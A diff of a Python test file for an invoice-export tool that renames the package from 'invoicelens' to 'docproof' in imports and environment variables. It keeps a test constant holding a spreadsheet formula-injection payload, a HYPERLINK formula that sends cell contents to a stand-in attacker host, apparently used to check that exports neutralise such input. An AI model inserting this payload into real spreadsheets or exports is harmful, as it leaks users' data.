@@ -10,11 +10,11 @@ from fakes import INVOICE, fake_llm
 from fastapi.testclient import TestClient
 from openpyxl import load_workbook
 
-from invoicelens import export, service
-from invoicelens.cli import main
-from invoicelens.models import ExtractionResult, Invoice
-from invoicelens.server import create_app
-from invoicelens.store import Store
+from docproof import export, service
+from docproof.cli import main
+from docproof.models import ExtractionResult, Invoice
+from docproof.server import create_app
+from docproof.store import Store
 
 EVIL = '=HYPERLINK("http://evil.example/?d="&A1,"Click")'
 
@@ -139,12 +139,12 @@ def test_api_download(store, monkeypatch):
     assert r.status_code == 200 and r.headers["content-disposition"] == 'attachment; filename="invoices.xlsx"'
     assert r.headers["x-exported-count"] == "3"
     assert client.get("/api/export?format=pdf").status_code == 422
-    monkeypatch.setenv("INVOICELENS_API_KEY", "k")
+    monkeypatch.setenv("DOCPROOF_API_KEY", "k")
     assert client.get("/api/export").status_code == 401
 
 
 def test_cli_export(store, tmp_path, monkeypatch, capsys):
-    monkeypatch.setenv("INVOICELENS_DATA_DIR", str(store.dir))
+    monkeypatch.setenv("DOCPROOF_DATA_DIR", str(store.dir))
     out = tmp_path / "p.xml"
     assert main(["export", "--format", "tally", "--include-pending", "--out", str(out)]) == 0
     assert out.exists() and len(ET.parse(out).getroot().findall(".//VOUCHER")) == 2
